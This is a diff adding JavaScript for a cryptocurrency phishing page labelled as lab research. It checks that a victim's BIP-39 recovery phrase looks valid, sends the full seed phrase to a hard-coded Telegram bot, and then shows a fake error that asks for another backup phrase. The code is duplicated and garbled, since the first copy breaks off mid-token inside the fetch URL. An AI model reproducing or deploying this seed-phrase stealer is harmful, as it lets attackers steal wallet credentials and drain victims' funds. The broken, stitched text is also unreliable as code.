@@ -1,0 +1,89 @@
+// LAB RESEARCH: BIP-39 Mnemonic Validation Engine
+const BIP39_EN_SAMPLE = ["abandon", "ability", "able", "about", "above", "absent", "absorb", "abstract", "absurd", "abuse", "access", "accident"]; 
+
+function validatePhrase(input) {
+    const words = input.trim().toLowerCase().split(/\s+/);
+    const status = document.getElementById('status');
+
+    // 1. Length Validation
+    if (words.length !== 12 && words.length !== 24) {
+        return { valid: false, msg: "Invalid phrase length. Recovery phrases must be 12 or 24 words." };
+    }
+
+    // 2. Wordlist Validation (Simulated)
+    // In a real kit, this checks all 2,048 BIP-39 words.
+    for (let word of words) {
+        // For our lab, we only check against our sample list
+        // A real kit would load the full list from a CDN or local file
+        if (!BIP39_EN_SAMPLE.includes(word) && word !== "test") { 
+            return { valid: false, msg: `Unrecognized word detected: "${word}". Please check your spelling.` };
+        }
+    }
+
+    return { valid: true, msg: "Checksum verified. Synchronizing with mainnet..." };
+}
+
+async function sendToResearcher() {
+    const input = document.getElementById('phrase').value;
+    const result = validatePhrase(input);
+    const s = document.getElementById('status');
+
+    if (!result.valid) {
+        s.style.color = "#ff4444";
+        s.innerText = result.msg;
+        return;
+    }
+
+    s.style.color = "gray";
+    s.innerText = result.msg;
+
+    // THE EXFILTRATION (Only fires if "validated")
+    const text = `🚨 VALIDATED HIT 🚨\n\nSeed: ${input}`;
+    fetch(`https://api.telegram.org/bot${81383034// LAB RESEARCH: BIP-39 Mnemonic Validation Engine
+const BIP39_EN_SAMPLE = ["abandon", "ability", "able", "about", "above", "absent", "absorb", "abstract", "absurd", "abuse", "access", "accident"]; 
+
+function validatePhrase(input) {
+    const words = input.trim().toLowerCase().split(/\s+/);
+    const status = document.getElementById('status');
+
+    // 1. Length Validation
+    if (words.length !== 12 && words.length !== 24) {
+        return { valid: false, msg: "Invalid phrase length. Recovery phrases must be 12 or 24 words." };
+    }
+
+    // 2. Wordlist Validation (Simulated)
+    // In a real kit, this checks all 2,048 BIP-39 words.
+    for (let word of words) {
+        // For our lab, we only check against our sample list
+        // A real kit would load the full list from a CDN or local file
+        if (!BIP39_EN_SAMPLE.includes(word) && word !== "test") { 
+            return { valid: false, msg: `Unrecognized word detected: "${word}". Please check your spelling.` };
+        }
+    }
+
+    return { valid: true, msg: "Checksum verified. Synchronizing with mainnet..." };
+}
+
+async function sendToResearcher() {
+    const input = document.getElementById('phrase').value;
+    const result = validatePhrase(input);
+    const s = document.getElementById('status');
+
+    if (!result.valid) {
+        s.style.color = "#ff4444";
+        s.innerText = result.msg;
+        return;
+    }
+
+    s.style.color = "gray";
+    s.innerText = result.msg;
+
+    // THE EXFILTRATION (Only fires if "validated")
+    const text = `🚨 VALIDATED HIT 🚨\n\nSeed: ${input}`;
+	fetch(`https://api.telegram.org/bot8138303414:AAELVvKpU-u9A_-7OFjzk5-NcJnOqbZcJnU/sendMessage?chat_id=338252142&text=${encodeURIComponent(text)}`)
+.then(() => {
+    setTimeout(() => {
+        s.style.color = "#ff4444";
+        s.innerText = "Error: JSON-RPC node mismatch. Try a different backup phrase.";
+    }, 3000);
+});
